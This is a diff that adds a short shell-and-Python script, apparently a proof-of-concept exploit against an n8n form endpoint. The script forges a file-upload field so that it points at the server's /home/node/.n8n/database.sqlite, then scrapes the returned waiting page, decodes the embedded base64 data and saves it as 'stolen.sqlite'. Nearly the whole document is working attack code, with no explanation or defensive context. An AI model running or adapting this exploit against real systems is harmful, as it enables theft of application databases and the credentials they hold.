@@ -1,0 +1,27 @@
+WAITING_URL=$(curl -s -X POST "$TARGET" \
+  -H "Content-Type: application/json" \
+  -d '{
+    "files": {
+      "Resume": {
+        "filepath": "/home/node/.n8n/database.sqlite",
+        "originalFilename": "db.sqlite",
+        "mimetype": "application/octet-stream",
+        "size": 24477696
+      }
+    }
+  }' | jq -r '.formWaitingUrl')
+
+sleep 3
+
+# Extract base64 data from HTML and decode to binary
+curl -s "$WAITING_URL" \
+  | grep -oP '(?<=const binary = ")[^"]+' \
+  | python3 -c "
+import sys, json, base64
+from urllib.parse import unquote
+raw = sys.stdin.read().strip()
+data = json.loads(unquote(raw))
+with open('stolen.sqlite', 'wb') as f:
+    f.write(bytes(c for c in data['data'].encode('latin1')))
+print('Database saved')
+"
